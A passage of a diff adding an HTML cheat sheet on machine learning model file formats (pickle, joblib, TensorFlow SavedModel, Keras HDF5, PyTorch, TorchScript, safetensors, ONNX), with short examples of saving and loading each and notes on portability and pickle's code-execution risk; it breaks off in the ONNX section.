@@ -1,0 +1,1006 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cheat Sheet: Machine Learning Model File Formats</title>
+<link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css" rel="stylesheet">
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/highlight.js@11.9.0/styles/vs2015.min.css">
+<style>
+  :root{
+    --biz-blue:#0d6efd;
+    --biz-blue-light:#6ea8fe;
+    --biz-blue-dark:#084298;
+    --biz-yellow:#ffc107;
+    --biz-red:#dc3545;
+    --biz-green:#198754;
+    --biz-purple:#6f42c1;
+    --nav-blue:#04264d;
+    --nav-yellow:#ffd60a;
+    --azure:#0078d4;
+  }
+  body{ background:#f7f8fa; margin:0; }
+
+  /* Sticky top nav */
+  .topnav{
+    position:sticky; top:0; z-index:1030;
+    background:var(--nav-blue);
+    color:var(--nav-yellow);
+    padding:.9rem 1.5rem;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    box-shadow:0 .15rem .5rem rgba(0,0,0,.25);
+  }
+  .topnav .brand{ display:inline-flex; align-items:center; text-decoration:none; }
+  .topnav .brand-logo{ height:44px; width:auto; display:block; }
+  .topnav .tagline{
+    font-weight:600; font-size:1.05rem; color:var(--nav-yellow);
+    letter-spacing:.15em; word-spacing:.6em; font-style:italic;
+  }
+  @media (max-width:576px){
+    .topnav{ flex-direction:column; text-align:center; gap:.4rem; padding:.75rem 1rem; }
+  }
+
+  section[id]{ scroll-margin-top:84px; }
+  html{ scroll-behavior:smooth; }
+
+  .hero{
+    background:linear-gradient(120deg, #04264d 0%, #0d6efd 55%, #0078d4 100%);
+    color:#fff;
+  }
+  .hero code{ color:#fff; background:rgba(255,255,255,.15); }
+  .accent-blue{ border-left:5px solid var(--biz-blue); }
+  .accent-green{ border-left:5px solid var(--biz-green); }
+  .accent-red{ border-left:5px solid var(--biz-red); }
+  .accent-yellow{ border-left:5px solid var(--biz-yellow); }
+  .accent-purple{ border-left:5px solid var(--biz-purple); }
+
+  .section-title{
+    display:inline-flex; align-items:center; gap:.6rem;
+    padding-bottom:.4rem; border-bottom:3px solid var(--azure);
+    margin-bottom:1.25rem;
+  }
+  .toc-num{
+    display:inline-flex; align-items:center; justify-content:center;
+    width:1.8rem; height:1.8rem; border-radius:50%;
+    background:var(--biz-yellow); color:#2b2b2b; font-weight:700; font-size:.85rem;
+    margin-right:.5rem; flex:none;
+  }
+  .toc-list a{ text-decoration:none; color:#212529; }
+  .toc-list a:hover{ color:var(--azure); text-decoration:underline; }
+  .toc-item{ display:flex; align-items:center; padding:.4rem 0; }
+  .back-to-top{ font-size:.85rem; }
+  .color-key-dot{ width:.9rem; height:.9rem; border-radius:50%; display:inline-block; margin-right:.4rem; }
+  table thead th{ background:#eef3fb; }
+
+  /* Numbers / stat callout windows */
+  .code-window{ background:#084298; border-radius:.5rem; overflow:hidden; margin:1rem 0 1.5rem; box-shadow:0 .25rem .75rem rgba(0,0,0,.3); }
+  .code-window .code-titlebar{
+    background:#323233; color:#cccccc; padding:.45rem .9rem; font-size:.8rem;
+    display:flex; align-items:center; gap:.4rem; font-family:'Segoe UI',Roboto,sans-serif;
+  }
+  .code-window .dot{ width:.7rem; height:.7rem; border-radius:50%; display:inline-block; }
+  .dot-red{ background:#ff5f56; } .dot-yellow{ background:#ffbd2e; } .dot-green{ background:#27c93f; }
+  .code-window .code-filename{ margin-left:.5rem; opacity:.85; }
+  .code-window pre{ margin:0 !important; padding:1rem 1.25rem !important; background:#084298 !important; overflow-x:auto; }
+  .code-window code, .code-window code *{ font-family:'Fira Code',Consolas,Monaco,monospace; font-size:.85rem; background:transparent !important; color:#ffffff !important; font-weight:700 !important; text-shadow:none; }
+
+  .badge-tool{ background:#04264d; color:var(--nav-yellow); }
+
+  /* Step-by-step walkthrough boxes */
+  .step-box{
+    background:#e9ecef;
+    border-radius:.5rem;
+    overflow:hidden;
+    margin:0 0 1.25rem;
+    box-shadow:0 .15rem .5rem rgba(0,0,0,.12);
+  }
+  .step-box .step-bar{
+    background:var(--nav-blue);
+    color:#5BF527;
+    font-weight:700;
+    padding:.5rem 1.1rem;
+    font-size:.95rem;
+    letter-spacing:.02em;
+  }
+  .step-box .step-bar .step-title{ font-weight:700; }
+  .step-box .step-body{ padding:1rem 1.25rem; }
+  .step-box .step-body p:last-child{ margin-bottom:0; }
+  .step-box .step-body ul:last-child, .step-box .step-body ol:last-child{ margin-bottom:0; }
+
+  .checklist{ list-style:none; padding-left:0; }
+  .checklist li{ padding:.15rem 0 .15rem 1.7rem; position:relative; }
+  .checklist li::before{
+    content:"\2610"; position:absolute; left:0; top:0;
+    font-size:1.1rem; color:var(--azure); line-height:1.4;
+  }
+
+  main pre{ border-radius:.5rem; margin:0 0 1rem; overflow-x:auto; box-shadow:0 .15rem .5rem rgba(0,0,0,.18); }
+  main pre code.hljs{ padding:1rem 1.25rem; border-radius:.5rem; font-size:.82rem; line-height:1.55; font-family:'Fira Code',Consolas,Monaco,monospace; }
+  .diagram-pre{ background:#04264d; color:#e6edf3; border-radius:.5rem; padding:1.1rem 1.25rem; overflow-x:auto; font-family:'Fira Code',Consolas,Monaco,monospace; font-size:.8rem; line-height:1.5; box-shadow:0 .15rem .5rem rgba(0,0,0,.25); }
+  .lib-table{ font-size:.85rem; }
+  .lib-table td, .lib-table th{ vertical-align:top; }
+  .lib-table td:first-child{ white-space:nowrap; }
+
+  .fmt-badge{
+    display:inline-block; font-family:'Fira Code',Consolas,Monaco,monospace;
+    font-size:.95rem; font-weight:700; padding:.2rem .55rem; border-radius:.35rem;
+    background:var(--nav-blue); color:var(--nav-yellow); margin-right:.5rem;
+  }
+  .risk-badge{ font-size:.72rem; font-weight:700; padding:.25rem .55rem; border-radius:1rem; letter-spacing:.03em; }
+  .risk-high{ background:#f8d7da; color:#842029; }
+  .risk-med{ background:#fff3cd; color:#664d03; }
+  .risk-low{ background:#d1e7dd; color:#0f5132; }
+
+  footer{ background:var(--nav-blue); }
+  footer a{ color:#fff; }
+</style>
+</head>
+<body>
+
+<!-- STICKY TOP NAV -->
+<div class="topnav">
+  <span class="brand"><img class="brand-logo" src="logo.svg" alt="RAG Champ"></span>
+  <div class="tagline">MLOps PLAYBOOK</div>
+</div>
+
+<!-- HERO -->
+<header class="hero py-5">
+  <div class="container">
+    <div class="row align-items-center">
+      <div class="col-lg-9">
+        <span class="badge rounded-pill bg-warning text-dark mb-3">MLOps Cheat Sheet &middot; <code style="background:rgba(0,0,0,.15);">Model Files</code></span>
+        <h1 class="display-6 fw-bold">Machine Learning Model File Formats — Cheat Sheet</h1>
+        <p class="lead mb-0">Training produces an in-memory model object &mdash; weights, tree splits, or a computation graph. To ship it, that object has to be <strong>serialized to disk</strong> so a separate process (an API, a batch job, a mobile app) can <strong>load it and run inference</strong> without retraining. This guide covers every model file format you'll actually meet in the wild: what it is, how it's created, how an app loads and uses it, and the trade-offs &mdash; starting with the one everyone hits first, <code>.pkl</code>.</p>
+      </div>
+    </div>
+  </div>
+</header>
+
+<main class="container my-5">
+
+  <!-- COLOR KEY -->
+  <div class="mb-5">
+    <div class="card border-0 shadow-sm">
+      <div class="card-body py-3">
+        <div class="row g-2 small text-center text-md-start">
+          <div class="col-6 col-md-2"><span class="color-key-dot" style="background:var(--biz-blue);"></span>Blue &mdash; how it works / the mechanism</div>
+          <div class="col-6 col-md-2"><span class="color-key-dot" style="background:var(--biz-green);"></span>Green &mdash; the takeaway / do this</div>
+          <div class="col-6 col-md-2"><span class="color-key-dot" style="background:var(--biz-red);"></span>Red &mdash; the constraint / risk</div>
+          <div class="col-6 col-md-2"><span class="color-key-dot" style="background:var(--biz-yellow);"></span>Yellow &mdash; context &amp; numbers</div>
+          <div class="col-6 col-md-2"><span class="color-key-dot" style="background:var(--biz-purple);"></span>Purple &mdash; what's inside / the parts</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- TOC -->
+  <section id="toc" class="mb-5">
+    <h2 class="section-title">Table of Contents</h2>
+    <div class="card shadow-sm">
+      <div class="card-body">
+        <div class="row toc-list">
+          <div class="col-md-6">
+            <div class="toc-item"><span class="toc-num">0</span><a href="#picture">The Lifecycle in One Picture</a></div>
+            <div class="toc-item"><span class="toc-num">1</span><a href="#pkl">.pkl / .pickle &mdash; Python Pickle</a></div>
+            <div class="toc-item"><span class="toc-num">2</span><a href="#joblib">.joblib &mdash; scikit-learn's Preferred Format</a></div>
+            <div class="toc-item"><span class="toc-num">3</span><a href="#savedmodel">SavedModel / .pb &mdash; TensorFlow</a></div>
+            <div class="toc-item"><span class="toc-num">4</span><a href="#h5">.h5 / .hdf5 &mdash; Keras / HDF5</a></div>
+            <div class="toc-item"><span class="toc-num">5</span><a href="#pt">.pt / .pth &mdash; PyTorch</a></div>
+            <div class="toc-item"><span class="toc-num">6</span><a href="#torchscript">TorchScript &mdash; Serialized PyTorch Graphs</a></div>
+            <div class="toc-item"><span class="toc-num">7</span><a href="#safetensors">.safetensors &mdash; Hugging Face's Safe Format</a></div>
+            <div class="toc-item"><span class="toc-num">8</span><a href="#onnx">.onnx &mdash; Open Neural Network Exchange</a></div>
+          </div>
+          <div class="col-md-6">
+            <div class="toc-item"><span class="toc-num">9</span><a href="#gguf">.gguf &mdash; Quantized LLMs for llama.cpp</a></div>
+            <div class="toc-item"><span class="toc-num">10</span><a href="#trees">.json / .ubj / .txt / .cbm &mdash; Tree Ensembles</a></div>
+            <div class="toc-item"><span class="toc-num">11</span><a href="#pmml">.pmml &mdash; Predictive Model Markup Language</a></div>
+            <div class="toc-item"><span class="toc-num">12</span><a href="#mlflow">MLmodel &mdash; MLflow's Packaging Wrapper</a></div>
+            <div class="toc-item"><span class="toc-num">13</span><a href="#edge">.tflite &amp; .mlmodel &mdash; Mobile / Edge Formats</a></div>
+            <div class="toc-item"><span class="toc-num">14</span><a href="#compare">Side-by-Side Comparison Table</a></div>
+            <div class="toc-item"><span class="toc-num">15</span><a href="#security">Security &mdash; The Pickle Problem</a></div>
+            <div class="toc-item"><span class="toc-num">16</span><a href="#decide">Decision Guide &mdash; Which Format to Pick</a></div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- 0. LIFECYCLE PICTURE -->
+  <section id="picture" class="mb-5">
+    <h2 class="section-title">0. The Lifecycle in One Picture</h2>
+
+    <div class="card shadow-sm accent-purple mb-4">
+      <div class="card-body">
+        <p class="mb-0">Every model file exists to answer one question: <strong>how do we move a trained object from the training process to the serving process</strong> &mdash; possibly a different machine, language, or years later &mdash; without losing (or re-computing) the weights it learned? The formats differ in <em>what</em> they capture (just weights? weights + architecture? weights + full computation graph?), <em>which language/runtime</em> can read them back, and <em>how safe</em> that read-back is.</p>
+      </div>
+    </div>
+
+    <pre class="diagram-pre">  TRAIN                    SERIALIZE                 STORE              LOAD & SERVE
+&#9484;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9488;      &#9484;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9488;      &#9484;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9488;      &#9484;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9488;
+&#9474; fit() /    &#9474;&#9472;&#9472;&#9658;&#9474; .save() / &#9474;&#9472;&#9472;&#9658;&#9474; local disk, &#9474;&#9472;&#9472;&#9658;&#9474; open file, deserialize,  &#9474;
+&#9474; train loop &#9474;      &#9474; pickle.dump&#9474;      &#9474; S3/Blob,    &#9474;      &#9474; rebuild model object,    &#9474;
+&#9474; produces:  &#9474;      &#9474; torch.save &#9474;      &#9474; model      &#9474;      &#9474; call .predict()/.forward()&#9474;
+&#9474; weights +  &#9474;      &#9474; ONNX export&#9474;      &#9474; registry   &#9474;      &#9474; inside the app process    &#9474;
+&#9474; (maybe)    &#9474;      &#9474; etc.       &#9474;      &#9474; (MLflow,   &#9474;      &#9474;                           &#9474;
+&#9474; graph      &#9474;      &#9474;            &#9474;      &#9474; W&amp;B, etc.) &#9474;      &#9474;                           &#9474;
+&#9492;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9496;      &#9492;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9496;      &#9492;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9496;      &#9492;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9472;&#9496;
+
+              What has to be captured varies by format:
+              1. WEIGHTS ONLY            (state_dict, .safetensors)  -- code must rebuild arch
+              2. WEIGHTS + ARCHITECTURE  (pickle, joblib, .h5)       -- one file is enough
+              3. FULL COMPUTATION GRAPH  (SavedModel, ONNX, TorchScript, GGUF) -- portable, no source code needed</pre>
+
+    <div class="card accent-green shadow-sm mt-3">
+      <div class="card-body py-2"><p class="mb-0 small"><strong>Rule of thumb:</strong> "weights only" formats are small and fast but need the exact model-building code to reload; "full graph" formats are self-contained and often cross-language, which is what you want for production serving, mobile, or handing a model to a team that doesn't have your training code.</p></div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 1. PKL -->
+  <section id="pkl" class="mb-5">
+    <h2 class="section-title">1. <span class="fmt-badge">.pkl / .pickle</span> Python Pickle</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">Pickle is Python's built-in, general-purpose <strong>object serializer</strong>. It doesn't know anything about "machine learning" &mdash; it just walks any Python object graph (a scikit-learn <code>Pipeline</code>, a dict of numpy arrays, a custom class instance) and writes a byte stream that reconstructs it later. Because scikit-learn estimators are plain Python objects, pickle became the default way to save them.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">1.1 <span class="step-title">&mdash; How it's created (training side)</span></div>
+      <div class="step-body">
+<pre><code class="language-python">from sklearn.ensemble import RandomForestClassifier
+import pickle
+
+model = RandomForestClassifier(n_estimators=300)
+model.fit(X_train, y_train)
+
+with open("model.pkl", "wb") as f:
+    pickle.dump(model, f, protocol=pickle.HIGHEST_PROTOCOL)
+</code></pre>
+        <p class="mb-0">The file stores the <strong>entire object</strong> &mdash; the fitted tree structure, hyperparameters, and the class definition reference (<code>sklearn.ensemble.RandomForestClassifier</code>) &mdash; not just numbers. That's why pickle can save arbitrary pipelines, custom transformers, even lambdas (with caveats).</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">1.2 <span class="step-title">&mdash; How an app loads and uses it (serving side)</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import pickle
+
+with open("model.pkl", "rb") as f:
+    model = pickle.load(f)          # reconstructs the exact Python object
+
+prediction = model.predict(X_new)   # same API as right after .fit()
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>The loading process needs the <strong>same library versions</strong> installed (e.g. scikit-learn) &mdash; pickle stores a reference to the class, not its code.</li>
+          <li><strong>Python-only.</strong> A Java or Node.js service cannot read a <code>.pkl</code> file directly.</li>
+          <li>Typical home: wrapped inside a FastAPI/Flask app, loaded once at startup, kept in memory, called per request.</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="row g-3">
+      <div class="col-md-6">
+        <div class="card h-100 accent-green shadow-sm">
+          <div class="card-body">
+            <h6 class="fw-bold">Strengths</h6>
+            <ul class="mb-0 small">
+              <li>Zero extra code &mdash; works for any scikit-learn model out of the box.</li>
+              <li>Captures full pipelines (preprocessing + model in one file).</li>
+              <li>Simple mental model: <code>dump</code> / <code>load</code>.</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+      <div class="col-md-6">
+        <div class="card h-100 accent-red shadow-sm">
+          <div class="card-body">
+            <h6 class="fw-bold">Weaknesses</h6>
+            <ul class="mb-0 small">
+              <li><strong>Security risk</strong> &mdash; loading a pickle can execute arbitrary code (see &sect;15).</li>
+              <li>Not portable across Python major versions or library versions reliably.</li>
+              <li>Not cross-language; not ideal for large numpy arrays (use joblib instead).</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-3"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 2. JOBLIB -->
+  <section id="joblib" class="mb-5">
+    <h2 class="section-title">2. <span class="fmt-badge">.joblib</span> scikit-learn's Preferred Format</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0"><code>joblib</code> is a pickle-compatible serializer optimized for objects that hold <strong>large numpy arrays</strong> &mdash; exactly what most scikit-learn models are full of. It's the format the scikit-learn docs actually recommend over raw <code>pickle</code>.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">2.1 <span class="step-title">&mdash; How it's created</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import joblib
+from sklearn.linear_model import LogisticRegression
+
+model = LogisticRegression().fit(X_train, y_train)
+joblib.dump(model, "model.joblib", compress=3)   # built-in compression
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">2.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import joblib
+
+model = joblib.load("model.joblib")
+prediction = model.predict(X_new)
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>Stores each large numpy array in its <strong>own memory block</strong>, which is faster to (de)serialize than pickle's generic approach and supports optional compression (<code>zlib</code>, <code>lz4</code>).</li>
+          <li>Same Python-only, same-version caveats as pickle &mdash; and the <strong>same code-execution risk</strong> on load, since it's built on pickle under the hood.</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="card accent-yellow shadow-sm">
+      <div class="card-body py-2"><p class="mb-0 small"><strong>Rule of thumb:</strong> classic scikit-learn model with numeric arrays &rarr; <code>joblib</code>. Arbitrary Python object graph (custom classes, mixed types) &rarr; plain <code>pickle</code>. Functionally they're close cousins.</p></div>
+    </div>
+
+    <p class="back-to-top mt-3"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 3. SAVEDMODEL -->
+  <section id="savedmodel" class="mb-5">
+    <h2 class="section-title">3. <span class="fmt-badge">SavedModel / .pb</span> TensorFlow</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">TensorFlow's native format is not one file but a <strong>directory</strong> containing the full computation graph (<code>saved_model.pb</code>), the trained weight values (<code>variables/</code>), and metadata (signatures for inputs/outputs). It's language-agnostic by design &mdash; the same directory loads in Python, Java, Go, C++, or via TensorFlow Serving.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">3.1 <span class="step-title">&mdash; How it's created</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import tensorflow as tf
+
+model = tf.keras.Sequential([...])
+model.fit(X_train, y_train, epochs=10)
+
+model.export("saved_model_dir")     # writes the SavedModel directory
+</code></pre>
+<pre class="diagram-pre">saved_model_dir/
+&#9500;&#9472;&#9472; saved_model.pb        # serialized computation graph + signatures
+&#9500;&#9472;&#9472; variables/
+&#9474;    &#9500;&#9472;&#9472; variables.data-00000-of-00001
+&#9474;    &#9492;&#9472;&#9472; variables.index
+&#9492;&#9472;&#9472; assets/                # vocab files, lookup tables, etc.</pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">3.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-python"># In Python
+model = tf.keras.layers.TFSMLayer("saved_model_dir", call_endpoint="serving_default")
+prediction = model(X_new)
+</code></pre>
+<pre><code class="language-bash"># As a production server (recommended for TF): TensorFlow Serving
+docker run -p 8501:8501 \
+  -v "$(pwd)/saved_model_dir:/models/mymodel/1" \
+  -e MODEL_NAME=mymodel tensorflow/serving
+
+curl -X POST http://localhost:8501/v1/models/mymodel:predict -d '{"instances": [...]}'
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>No Python needed at serving time if you use <strong>TensorFlow Serving</strong> or the C++/Java runtime &mdash; the graph is self-describing.</li>
+          <li>Safe to load from untrusted sources relative to pickle &mdash; it's a graph definition, not arbitrary bytecode (though TF's op set can still be abused; treat model sources as you would any dependency).</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 4. H5 -->
+  <section id="h5" class="mb-5">
+    <h2 class="section-title">4. <span class="fmt-badge">.h5 / .hdf5</span> Keras / HDF5</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">HDF5 (Hierarchical Data Format 5) is a general scientific-data container; Keras used it for years as a single-file alternative to SavedModel. It stores layer configs (as JSON), weight arrays, and the optimizer state in one <code>.h5</code> file. <strong>Now considered legacy</strong> in favor of the native <code>.keras</code> format and SavedModel, but still extremely common in existing codebases and tutorials.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">4.1 <span class="step-title">&mdash; How it's created &amp; loaded</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import tensorflow as tf
+
+model = tf.keras.Sequential([...])
+model.fit(X_train, y_train)
+model.save("model.h5")                       # single-file save (legacy API)
+# Newer Keras: model.save("model.keras")
+
+# --- serving side ---
+model = tf.keras.models.load_model("model.h5")
+prediction = model.predict(X_new)
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>Single file, human-inspectable structure via any HDF5 viewer (e.g. <code>h5py</code>, HDFView) &mdash; useful for debugging weight shapes.</li>
+          <li>Custom layers/losses must be passed to <code>load_model(..., custom_objects={...})</code> or loading fails.</li>
+          <li>Migrate to <code>.keras</code> (a zip of JSON config + <code>.safetensors</code>-style weights) for new projects &mdash; it fixes several HDF5 versioning quirks.</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 5. PT/PTH -->
+  <section id="pt" class="mb-5">
+    <h2 class="section-title">5. <span class="fmt-badge">.pt / .pth</span> PyTorch</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">PyTorch uses its own pickle-based serializer (<code>torch.save</code>/<code>torch.load</code>). The idiomatic pattern saves only the <strong>state_dict</strong> &mdash; an ordered dict of parameter tensors &mdash; not the model class itself, because pickling arbitrary Python classes is fragile across code changes.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">5.1 <span class="step-title">&mdash; How it's created (recommended: state_dict)</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import torch
+
+model = MyNet()
+# ... train ...
+torch.save(model.state_dict(), "model.pt")   # weights only, not the class
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">5.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import torch
+
+model = MyNet()                                    # must rebuild the SAME architecture in code
+model.load_state_dict(torch.load("model.pt", weights_only=True))
+model.eval()                                        # disable dropout/batchnorm training behavior
+
+with torch.no_grad():
+    prediction = model(X_new)
+</code></pre>
+        <ul class="checklist mb-0">
+          <li><code>weights_only=True</code> (default since PyTorch 2.6) restricts unpickling to tensors/primitives only &mdash; closes most of the pickle RCE hole for <code>.pt</code> files.</li>
+          <li>The alternative, <code>torch.save(model, "model.pt")</code>, pickles the <strong>whole object</strong> like plain pickle &mdash; convenient but reintroduces the security and version-fragility issues of &sect;1 and &sect;15.</li>
+          <li>Still Python + PyTorch only at this stage &mdash; for cross-language or mobile serving, export to TorchScript or ONNX (&sect;6, &sect;8).</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 6. TORCHSCRIPT -->
+  <section id="torchscript" class="mb-5">
+    <h2 class="section-title">6. TorchScript &mdash; Serialized PyTorch Graphs</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">TorchScript compiles a PyTorch <code>nn.Module</code> into a <strong>self-contained, statically-typed graph</strong> that doesn't need the original Python class to reload &mdash; the closest PyTorch equivalent to TensorFlow's SavedModel. It can run in the C++ <code>libtorch</code> runtime with no Python interpreter at all, which is why it's used for low-latency and mobile serving.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">6.1 <span class="step-title">&mdash; How it's created</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import torch
+
+model = MyNet()
+model.eval()
+
+scripted = torch.jit.script(model)          # or torch.jit.trace(model, example_input)
+scripted.save("model_scripted.pt")
+</code></pre>
+        <p class="mb-0"><code>script</code> parses your Python control flow (loops, ifs); <code>trace</code> records one example execution &mdash; use <code>trace</code> for simple feed-forward nets, <code>script</code> when the forward pass has data-dependent branching.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">6.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-python"># Python — no need to import MyNet's class definition
+model = torch.jit.load("model_scripted.pt")
+model.eval()
+prediction = model(X_new)
+</code></pre>
+<pre><code class="language-cpp">// C++ — via libtorch, no Python runtime at all
+#include &lt;torch/script.h&gt;
+torch::jit::script::Module module = torch::jit::load("model_scripted.pt");
+auto output = module.forward({input_tensor}).toTensor();
+</code></pre>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 7. SAFETENSORS -->
+  <section id="safetensors" class="mb-5">
+    <h2 class="section-title">7. <span class="fmt-badge">.safetensors</span> Hugging Face's Safe Format</h2>
+
+    <div class="card shadow-sm accent-green mb-4">
+      <div class="card-body">
+        <p class="mb-0">Created by Hugging Face specifically to fix pickle's security problem for the model-sharing ecosystem. A <code>.safetensors</code> file is a flat, <strong>simple binary layout</strong>: a JSON header describing tensor names/shapes/dtypes/byte-offsets, followed by the raw tensor bytes. There is <strong>no executable code path</strong> in the format at all &mdash; loading it can only ever produce arrays, never run arbitrary code. It is now the default weight format on the Hugging Face Hub.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">7.1 <span class="step-title">&mdash; How it's created</span></div>
+      <div class="step-body">
+<pre><code class="language-python">from safetensors.torch import save_file
+import torch
+
+state_dict = model.state_dict()             # any dict[str, torch.Tensor]
+save_file(state_dict, "model.safetensors")
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">7.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-python">from safetensors.torch import load_file
+
+state_dict = load_file("model.safetensors")
+model.load_state_dict(state_dict)
+model.eval()
+</code></pre>
+<pre><code class="language-python"># Most common in practice: transformers auto-detects the format
+from transformers import AutoModel
+model = AutoModel.from_pretrained("org/model-name")   # picks .safetensors over .bin if present
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>Supports <strong>zero-copy / memory-mapped loading</strong> &mdash; the OS pages tensor bytes in lazily, which speeds up cold starts for huge LLM checkpoints.</li>
+          <li>Weights-only format &mdash; like <code>.pt</code> state_dicts, your code must already know the model architecture to rebuild it.</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 8. ONNX -->
+  <section id="onnx" class="mb-5">
+    <h2 class="section-title">8. <span class="fmt-badge">.onnx</span> Open Neural Network Exchange</h2>
+
+    <div class="card shadow-sm accent-purple mb-4">
+      <div class="card-body">
+        <p class="mb-0">ONNX is a <strong>framework-neutral, protobuf-based</strong> graph format backed by Microsoft, Meta, and others. Train in PyTorch or TensorFlow or scikit-learn, export once to <code>.onnx</code>, and run it anywhere the <strong>ONNX Runtime</strong> exists &mdash; Python, C#, Java, JavaScript (browser via WASM), mobile, or embedded &mdash; often noticeably faster than the original framework's runtime because of graph-level optimizations.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">8.1 <span class="step-title">&mdash; How it's created (export)</span></div>
+      <div class="step-body">
+<pre><code class="language-python"># From PyTorch
+import torch
+torch.onnx.export(model, example_input, "model.onnx",
+                   input_names=["input"], output_names=["output"],
+                   dynamic_axes={"input": {0: "batch"}})
+</code></pre>
+<pre><code class="language-python"># From scikit-learn
+from skl2onnx import to_onnx
+onnx_model = to_onnx(sk_model, X_train[:1].astype("float32"))
+with open("model.onnx", "wb") as f:
+    f.write(onnx_model.SerializeToString())
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">8.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import onnxruntime as ort
+import numpy as np
+
+session = ort.InferenceSession("model.onnx", providers=["CPUExecutionProvider"])
+outputs = session.run(None, {"input": X_new.astype(np.float32)})
+</code></pre>
